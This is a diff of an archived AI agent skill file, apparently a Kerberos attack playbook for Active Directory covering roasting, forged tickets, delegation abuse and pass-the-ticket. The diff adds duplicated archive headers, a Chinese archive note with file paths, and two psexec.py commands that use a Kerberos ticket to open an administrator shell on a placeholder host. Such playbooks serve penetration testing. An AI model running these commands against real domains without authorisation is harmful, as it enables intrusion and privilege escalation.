@@ -1,10 +1,15 @@
 <!-- archived from /root/.hermes/skills/security/active-directory-kerberos-attacks/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/active-directory-kerberos-attacks/SKILL.md on 2026-10-21 -->
+
 ---
 name: active-directory-kerberos-attacks
 description: >-
   Kerberos attack playbook for Active Directory. Use when targeting AD authentication via AS-REP roasting, Kerberoasting, golden/silver/diamond tickets, delegation abuse, or pass-the-ticket attacks.
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/active-directory-kerberos-attacks`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/active-directory-kerberos-attacks/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/active-directory-kerberos-attacks`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/active-directory-kerberos-attacks/…')`，不要相对 `references/legacy/` 解析。
 
@@ -313,3 +318,9 @@ AD environment — targeting Kerberos
 └── Have .kirbi / .ccache ticket?
     └── Pass-the-Ticket → use directly (§6)
 ```
+
+## 壳层新增（2026-11-21 同步）
+
+tags: [kerberoasting, kerberoast, asreproast, as-rep, 域内认证, 票据, 域内提权]
+psexec.py -k -no-pass DOMAIN/administrator@TARGET.DOMAIN.COM
+psexec.py -k -no-pass DOMAIN/administrator@target.domain.com
